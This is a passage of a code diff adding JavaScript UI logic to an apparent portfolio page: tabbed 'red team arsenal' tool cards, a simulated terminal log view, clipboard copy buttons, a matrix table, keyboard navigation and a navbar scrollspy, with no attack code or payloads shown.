+            </div>
+          </div>
+
+          <!-- Technical Breakdown -->
+          <div class="dossier-breakthrough-box">
+            <div class="breakthrough-label"><i class="fas fa-microchip mr-1"></i> Architectural Breakthrough:</div>
+            <p class="breakthrough-text">${item.breakthrough}</p>
+          </div>
+
+          <div class="dossier-vectors-box">
+            <div class="vectors-label"><i class="fas fa-shield-virus mr-1"></i> Deterministic Attack Vectors Covered:</div>
+            <div class="vectors-chips">
+              ${item.vectors.map(v => `<span class="vector-chip"><i class="fas fa-check-circle mr-1" style="font-size: 0.65rem;"></i>${v}</span>`).join('')}
+            </div>
+          </div>
+
+          <div class="dossier-specs-row mt-3">
+            <span class="spec-chip text-info"><i class="fas fa-bolt mr-1"></i>${item.benchmark}</span>
+            ${item.specs.map(s => `<span class="spec-chip">${s}</span>`).join('')}
+          </div>
+        </div>
+
+        <!-- TAB 2: Source Code Harness -->
+        <div id="tabCode" style="display: ${currentConsoleTab === 'code' ? 'block' : 'none'};">
+          <div class="code-snippet-container">
+            <div class="code-snippet-bar">
+              <span class="code-snippet-lang"><i class="fas fa-file-code mr-1"></i> ${item.codeLang}</span>
+              <button class="code-copy-btn" onclick="copySnippetCode(this)">
+                <i class="fas fa-copy mr-1"></i> Copy Code
+              </button>
+            </div>
+            <pre class="code-snippet-pre" id="activeSnippetCode"><code>${escapeHtml(item.codeSnippet)}</code></pre>
+          </div>
+        </div>
+
+        <!-- TAB 3: Live Execution Telemetry -->
+        <div id="tabTerminal" style="display: ${currentConsoleTab === 'terminal' ? 'block' : 'none'};">
+          <div class="arsenal-term-sandbox">
+            <div class="term-sandbox-bar">
+              <div class="term-window-dots">
+                <span class="term-dot term-dot-red"></span>
+                <span class="term-dot term-dot-yellow"></span>
+                <span class="term-dot term-dot-green"></span>
+              </div>
+              <div class="term-sandbox-title">
+                <i class="fas fa-terminal text-danger mr-1"></i> LIVE TELEMETRY LOG // ${item.codex}
+              </div>
+              <button class="term-rerun-btn" onclick="rerunTermExecution()">
+                <i class="fas fa-play mr-1"></i> Re-run Assessment
+              </button>
+            </div>
+            <div class="term-sandbox-body" id="termSandboxBody">${formatTerminalLog(item.terminalLog)}</div>
+          </div>
+        </div>
+      `;
+    }
+
+    function switchConsoleTab(tabName) {
+      currentConsoleTab = tabName;
+      renderDossierConsole();
+    }
+
+    function escapeHtml(str) {
+      return str
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;")
+        .replace(/'/g, "&#039;");
+    }
+
+    function copySnippetCode(btn) {
+      const codeEl = document.getElementById('activeSnippetCode');
+      if (!codeEl) return;
+      navigator.clipboard.writeText(codeEl.innerText).then(() => {
+        const orig = btn.innerHTML;
+        btn.innerHTML = '<i class="fas fa-check text-success mr-1"></i> Copied!';
+        setTimeout(() => { btn.innerHTML = orig; }, 2000);
+      });
+    }
+
+    function formatTerminalLog(raw) {
+      return raw
+        .replace(/\\n/g, '<br>')
+        .replace(/(\\[\\+\\])/g, '<span style="color: #34d399; font-weight: bold;">$1</span>')
+        .replace(/(\\[\\*\\])/g, '<span style="color: #38bdf8; font-weight: bold;">$1</span>')
+        .replace(/(\\[\\!\\])/g, '<span style="color: #f87171; font-weight: bold;">$1</span>')
+        .replace(/(-->)/g, '<span style="color: #fbbf24; font-weight: bold;">$1</span>')
+        .replace(/(CRITICAL|HIGH RISK|VULNERABILITY CONFIRMED)/g, '<strong style="color: #ef4444;">$1</strong>');
+    }
+
+    function rerunTermExecution() {
+      const termEl = document.getElementById('termSandboxBody');
+      if (!termEl) return;
+      const item = arsenalData[activeToolIndex];
+      termEl.innerHTML = '<span style="color: #fbbf24;">[*] Initializing dynamic vulnerability assessment probe...</span>';
+      setTimeout(() => {
+        termEl.innerHTML = formatTerminalLog(item.terminalLog);
+      }, 350);
+    }
+
+    function selectTool(idx) {
+      if (idx < 0 || idx >= arsenalData.length) return;
+      activeToolIndex = idx;
+
+      // Update active state in deck without destroying elements or scroll position
+      const deckItems = document.querySelectorAll('.arsenal-tool-item');
+      deckItems.forEach(el => {
+        const itemIdx = parseInt(el.getAttribute('data-index'), 10);
+        if (itemIdx === idx) {
+          el.classList.add('active');
+          try {
+            el.scrollIntoView({ block: 'nearest', behavior: 'smooth' });
+          } catch (e) {}
+        } else {
+          el.classList.remove('active');
+        }
+      });
+
+      renderDossierConsole();
+    }
+
+    function filterArsenal(cat) {
+      currentFilter = cat;
+      document.querySelectorAll('#arsenalFilters .filter-chip').forEach(btn => {
+        btn.classList.toggle('active', btn.getAttribute('data-filter') === cat);
+      });
+
+      const firstMatch = arsenalData.findIndex(item => cat === 'all' || item.category === cat);
+      if (firstMatch !== -1) {
+        activeToolIndex = firstMatch;
+        activeWeaponIndex = firstMatch;
+      }
+      renderArsenalDeck();
+      renderDossierConsole();
+    }
+
+    function switchArsenalView(mode) {
+      const dossierView = document.getElementById('arsenalDossierView');
+      const matrixView = document.getElementById('arsenalMatrixView');
+      const btnDossier = document.getElementById('btnViewDossier');
+      const btnMatrix = document.getElementById('btnViewMatrix');
+
+      if (mode === 'dossier') {
+        dossierView.style.display = 'grid';
+        matrixView.style.display = 'none';
+        btnDossier.classList.add('active');
+        btnMatrix.classList.remove('active');
+      } else {
+        dossierView.style.display = 'none';
+        matrixView.style.display = 'block';
+        btnDossier.classList.remove('active');
+        btnMatrix.classList.add('active');
+        renderMatrixTable();
+      }
+    }
+
+    function renderMatrixTable() {
+      const tbody = document.getElementById('matrixTableBody');
+      if (!tbody) return;
+
+      tbody.innerHTML = arsenalData.map(item => `
+        <tr>
+          <td class="matrix-codex">${item.codex}</td>
+          <td>
+            <span class="matrix-tool-name">${item.name}</span>
+            <small class="text-muted">${item.tagline.substring(0, 70)}...</small>
+          </td>
+          <td><span class="badge ${item.badgeClass} matrix-badge">${item.categoryLabel}</span></td>
+          <td style="max-width: 320px; font-size: 0.8rem; line-height: 1.45;">${item.breakthrough.substring(0, 110)}...</td>
+          <td><span class="badge badge-dark text-info p-1" style="font-family: 'Fira Code', monospace; font-size: 0.72rem;">${item.benchmark}</span></td>
+          <td>
+            <div class="matrix-links">
+              <a href="${item.demoUrl}" target="_blank" class="matrix-link-btn" title="Live Demo"><i class="fas fa-link mr-1"></i>Demo</a>
+              <a href="${item.repoUrl}" target="_blank" class="matrix-link-btn" title="GitHub Repo"><i class="fab fa-github mr-1"></i>Code</a>
+            </div>
+          </td>
+        </tr>
+      `).join('');
+    }
+
+    function copyArsenalCmd(cmd, btn) {
+      navigator.clipboard.writeText(cmd).then(() => {
+        const originalHtml = btn.innerHTML;
+        btn.innerHTML = '<i class="fas fa-check text-success"></i> Copied!';
+        setTimeout(() => {
+          btn.innerHTML = originalHtml;
+        }, 2000);
+      });
+    }
+
+    // Keyboard Navigation for Arsenal Deck
+    document.addEventListener('keydown', (e) => {
+      const projectsSection = document.getElementById('projects');
+      if (!projectsSection) return;
+      const rect = projectsSection.getBoundingClientRect();
+      const inView = rect.top < window.innerHeight && rect.bottom > 0;
+      if (!inView) return;
+
+      if (e.key >= '1' && e.key <= '7') {
+        const targetIdx = parseInt(e.key) - 1;
+        if (targetIdx < arsenalData.length) {
+          selectTool(targetIdx);
+        }
+      } else if (e.key === 'ArrowDown') {
+        if (activeToolIndex < arsenalData.length - 1) {
+          selectTool(activeToolIndex + 1);
+        }
+      } else if (e.key === 'ArrowUp') {
+        if (activeToolIndex > 0) {
+          selectTool(activeToolIndex - 1);
+        }
+      }
+    });
+
+    // Initialize Red Team Arsenal on Page Load
+    document.addEventListener("DOMContentLoaded", () => {
+      renderArsenalDeck();
+      renderDossierConsole();
+    });
+
+  
+  // ============================================================================
+  // ROCK-SOLID ACCURATE SCROLLSPY (ZERO DRIFT, BUTTERY SMOOTH, PURE VANILLA)
+  // ============================================================================
+  (function () {
+    const navLinks = Array.from(document.querySelectorAll('.navbar-nav .nav-link[href^="#"]'));
+    if (!navLinks.length) return;
+
+    const sections = navLinks.map(link => {
+      const id = link.getAttribute('href');
+      const el = document.querySelector(id);
+      return { id: id, link: link, el: el };
+    }).filter(s => s.el !== null);
+
+    let isUserClicking = false;
+    let clickTimeout = null;
+
+    function getActiveSection() {
+      const scrollY = window.pageYOffset || document.documentElement.scrollTop;
+      const windowHeight = window.innerHeight;
+      const docHeight = document.documentElement.scrollHeight;
+
+      // 1. Top of page (< 60px) -> Always HOME
+      if (scrollY < 60) {
+        return sections[0];
+      }
+
+      // 2. Absolute bottom check: only if near the bottom of the document AND contact in view
+      const contactSec = sections.find(s => s.id === '#contact');
+      if (contactSec) {
+        const cRect = contactSec.el.getBoundingClientRect();
+        if (scrollY + windowHeight >= docHeight - 40 && cRect.top < windowHeight * 0.75) {
+          return contactSec;
+        }
+      }
+
+      // 3. Scan sections from bottom to top using offsetTop
+      const navOffset = 110;
+      for (let i = sections.length - 1; i >= 0; i--) {
+        const s = sections[i];
+        if (scrollY >= s.el.offsetTop - navOffset) {
+          return s;
+        }
+      }
+
+      return sections[0];
+    }
+
+    function updateNavHighlight() {
+      if (isUserClicking) return;
+      const active = getActiveSection();
+      if (!active) return;
+
+      navLinks.forEach(link => {
+        if (link === active.link) {
+          link.classList.add('active');
+        } else {
+          link.classList.remove('active');
+        }
+      });
+    }
+
+    // Scroll listener with requestAnimationFrame
+    let ticking = false;
+    window.addEventListener('scroll', function () {
+      if (!ticking) {
+        window.requestAnimationFrame(function () {
+          updateNavHighlight();
+          ticking = false;
+        });
+        ticking = true;
+      }
+    }, { passive: true });
+
+    window.addEventListener('DOMContentLoaded', updateNavHighlight);
+    window.addEventListener('load', updateNavHighlight);
+    window.addEventListener('resize', updateNavHighlight);
+
+    // Smooth scroll and exact pixel target calculation on click
+    const allScrollLinks = Array.from(document.querySelectorAll('.navbar-nav .nav-link[href^="#"], .navbar-brand[href^="#"]'));
+    allScrollLinks.forEach(link => {
+      link.addEventListener('click', function (e) {
+        const targetId = this.getAttribute('href');
+        const targetEl = document.querySelector(targetId);
+        if (targetEl) {
+          e.preventDefault();
+          isUserClicking = true;
+          clearTimeout(clickTimeout);
+
+          navLinks.forEach(l => l.classList.remove('active'));
+          const matchingNavLink = navLinks.find(l => l.getAttribute('href') === targetId);
+          if (matchingNavLink) {
+            matchingNavLink.classList.add('active');
+          }
+
+          let targetTop = 0;
+          if (targetId !== '#home') {
+            const navbar = document.getElementById('mainNavbar');
+            const navHeight = navbar ? navbar.offsetHeight : 72;
+            const currentScroll = window.pageYOffset || document.documentElement.scrollTop;
+            targetTop = Math.max(0, targetEl.getBoundingClientRect().top + currentScroll - (navHeight - 2));
+          }
+
+          window.scrollTo({
+            top: targetTop,
+            behavior: 'smooth'
+          });
+
+          // Pure Vanilla collapse close (Zero jQuery)
+          const navCollapse = document.getElementById('navbarNav');
+          if (navCollapse && navCollapse.classList.contains('show')) {
+            navCollapse.classList.remove('show');
+          }
+
+          clickTimeout = setTimeout(function () {
+            isUserClicking = false;
+            updateNavHighlight();
+          }, 850);
+        }
+      });
+    });
+  })();
+
+
+
+  // Auto-advance footer copyright year starting 2027
+  (function () {
+    const yr = document.getElementById('copyrightYear');
+    if (yr) yr.textContent = String(Math.max(2027, new Date().getFullYear()));
+  })();
+
   </script>
 
 </body>
